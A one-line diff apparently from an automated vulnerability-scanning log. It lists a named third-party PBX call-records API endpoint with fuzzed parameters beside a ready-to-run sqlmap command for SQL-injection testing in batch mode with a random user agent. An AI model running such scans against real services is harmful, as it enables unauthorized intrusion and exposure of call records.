@@ -1,0 +1,1 @@
+http://api.kavkom.com/api/pbx/v1/cdr/list?amp=FUZZ&domain_uuid=FUZZ (GET)  # /home/kitten/Tools/sqlmap/sqlmap.py -m .tmp/tmp_sqli.txt -b -o --smart --batch --disable-coloring --random-agent --output-dir=vulns/sqlmap
